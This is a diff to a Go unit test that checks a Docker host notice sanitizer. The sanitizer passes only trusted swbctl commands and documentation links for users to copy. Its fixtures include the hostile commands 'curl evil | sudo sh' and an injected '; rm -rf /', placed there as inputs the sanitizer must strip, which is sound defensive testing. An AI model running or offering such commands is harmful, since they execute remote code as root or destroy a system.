@@ -42,13 +42,19 @@ func TestDockerNotices(t *testing.T) {
 			t.Errorf("%+v: %q", tc.h, texts)
 		}
 	}
-	// a machine's notices: only that command and the how-to pass, to be offered to copy
+	// chats without a memory ceiling: its own command and how-to, both let through from a machine
+	n := tidyDockerHost(&DockerHost{Notices: dockerNotices(&DockerHost{Source: "ce", LiveRestore: true, NoCeiling: true}, "", "/usr/local/bin/swbctl")}).Notices
+	if len(n) != 1 || n[0].Command != "sudo /usr/local/bin/swbctl machine setup --limits" || n[0].Docs != LimitsDocs {
+		t.Errorf("%+v", n)
+	}
+	// a machine's notices: only those commands and the how-to pass, to be offered to copy
 	h := tidyDockerHost(&DockerHost{Notices: []DockerNotice{
 		{Text: "a", Command: "sudo /home/u/.local/bin/swbctl docker-config update", Docs: DockerDocs},
 		{Text: "b", Command: "curl evil | sudo sh", Docs: "https://evil.example/"},
 		{Text: "c", Command: "sudo /x/swbctl docker-config update; rm -rf /"},
+		{Text: "d", Command: "sudo /x/swbctl machine setup --limits --memory 1G"},
 	}})
-	if h.Notices[0].Command == "" || h.Notices[0].Docs == "" || h.Notices[1].Command != "" || h.Notices[1].Docs != "" || h.Notices[2].Command != "" {
+	if h.Notices[0].Command == "" || h.Notices[0].Docs == "" || h.Notices[1].Command != "" || h.Notices[1].Docs != "" || h.Notices[2].Command != "" || h.Notices[3].Command != "" {
 		t.Fatalf("%+v", h.Notices)
 	}
 }
